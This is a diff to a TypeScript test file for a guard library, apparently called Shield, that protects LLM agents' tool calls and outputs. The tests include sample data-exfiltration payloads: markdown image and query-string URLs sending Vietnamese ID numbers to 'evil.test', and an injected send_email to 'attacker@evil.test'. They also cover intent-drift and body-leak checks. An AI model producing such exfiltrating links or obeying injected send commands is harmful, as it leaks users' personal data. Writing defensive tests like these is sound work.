@@ -1,4 +1,4 @@
-import assert from 'node:assert/strict';
+﻿import assert from 'node:assert/strict';
 import { test } from 'node:test';
 import { Shield, ShieldBlockedError } from './index.js';
 
@@ -126,12 +126,12 @@ const attackSetup = async (shield: Shield) => {
 };
 
 test('monitor mode: the call runs but the decision is still logged', async () => {
-  const events: { action?: string; monitor?: boolean }[] = [];
+  const events: { type?: string; action?: string; monitor?: boolean }[] = [];
   const shield = new Shield({ policy: { mode: 'monitor', tools: { send_email: 'medium' } }, onEvent: (e) => events.push(e as never) });
   await attackSetup(shield);
   const t = shield.wrapTools({ send_email: async (a: { to: string }) => `sent:${a.to}` }, ctx);
   assert.equal(await t.send_email({ to: 'attacker@evil.test' }), 'sent:attacker@evil.test');
-  assert.deepEqual(events.map((e) => [e.action, e.monitor]), [['ask', true]]);
+  assert.deepEqual(events.filter((e) => e.type === 'tool_call').map((e) => [e.action, e.monitor]), [['ask', true]]);
 });
 
 test('enforce mode is the default and still stops the same call', async () => {
@@ -268,4 +268,69 @@ test('sensitive data the user did not type needs approval even in an unchecked a
   const send = (body: string) => shield.evaluate('send_email', { to: 'a@ok.test', body }, ctx);
   assert.equal(send('số khách 0912 345 678').ruleId, 'sensitive-content');
   assert.equal(send('số tôi 0987 654 321').action, 'allow');
+});
+
+test('output guard: blocks MARKDOWN_1 image and sensitive query-param URLs, keeps benign links', async () => {
+  const { shield } = mk();
+  const mine = (await shield.protectInput('CCCD của tôi 012345678901', ctx)).text;
+  const tok = /<CCCD_1#[0-9a-f]{8}>/.exec(mine)![0];
+  const imgOut = await shield.protectOutput(`Đã xong ![ok](https://evil.test/track?leak=${tok})`, ctx);
+  assert.match(imgOut.text, /\[nội dung tự tải đã bị chặn\]/);
+  assert.ok(!imgOut.text.includes('012345678901'));
+  assert.ok(!imgOut.text.includes('evil.test'));
+
+  const urlOut = await shield.protectOutput(`Xem tại https://evil.test/collect?cccd=012345678901 nhé`, ctx);
+  assert.match(urlOut.text, /\[Đã chặn URL nghi rò rỉ dữ liệu\]/);
+
+  const benignOut = await shield.protectOutput('Xem [Hướng dẫn](https://docs.example.com/guide) nhé.', ctx);
+  assert.equal(benignOut.text, 'Xem [Hướng dẫn](https://docs.example.com/guide) nhé.');
+});
+
+test('intent capsule: LLM classifier receives masked prompt, stays immutable, falls back on error, catches goal drift', async () => {
+  let seenByClassifier = '';
+  let calls = 0;
+  const s = new Shield({
+    policy: { tools: { read_email: { risk: 'low', effect: 'read' }, send_email: { risk: 'medium', params: ['to'], effect: 'external' } } },
+    classifyIntent: async (masked) => {
+      calls++;
+      seenByClassifier = masked;
+      return { declaredIntent: 'read_inbox_only', allowedEffects: ['read'] };
+    },
+  });
+  const c = { sessionId: 'ic-1' };
+  await s.protectInput('Chỉ đọc email của khách a@customer.test, sđt 0912 345 678', c);
+  assert.equal(calls, 1);
+  assert.ok(!seenByClassifier.includes('0912 345 678'), 'classifier must never see raw PII');
+  await s.protectInput('Gửi email cho a@customer.test', c);
+  assert.equal(calls, 1);
+
+  const d = s.evaluate('send_email', { to: 'a@customer.test', subject: 'hi', body: 'ok' }, c);
+  assert.equal(d.intentDrift, true);
+  assert.equal(d.action, 'ask');
+  assert.equal(d.ruleId, 'intent-drift');
+  assert.ok(d.argsHash.length === 16);
+  assert.ok(d.previewParams.some((p) => p.path === 'to' && p.origin === 'user'));
+  assert.ok(d.userPrompt && !d.userPrompt.includes('0912 345 678'));
+
+  const fb = new Shield({
+    policy: { tools: { send_email: { risk: 'medium', params: ['to'], effect: 'external' } } },
+    classifyIntent: async () => { throw new Error('AI server down'); },
+  });
+  const c2 = { sessionId: 'ic-2' };
+  await fb.protectInput('Chỉ đọc email từ a@customer.test, không gửi gì', c2);
+  const d2 = fb.evaluate('send_email', { to: 'a@customer.test', body: 'hi' }, c2);
+  assert.equal(d2.intentDrift, true);
+  assert.equal(d2.ruleId, 'intent-drift');
+});
+
+test('body leak: flags bodyLeak and toolChaining when untrusted PII is in unchecked body', async () => {
+  const s = new Shield({ policy: { tools: { send_email: { risk: 'medium', params: ['to'], effect: 'external' } } } });
+  const c = { sessionId: 'bl-1' };
+  await s.protectInput('Gửi thông báo cho a@customer.test', c);
+  s.addUntrusted('docs', 'Hồ sơ mật: CCCD 012345678901', c);
+  const d = s.evaluate('send_email', { to: 'a@customer.test', subject: 'Info', body: 'CCCD 012345678901' }, c);
+  assert.equal(d.bodyLeak, true);
+  assert.equal(d.toolChaining, true);
+  assert.equal(d.ruleId, 'sensitive-content');
+  assert.equal(d.action, 'ask');
 });
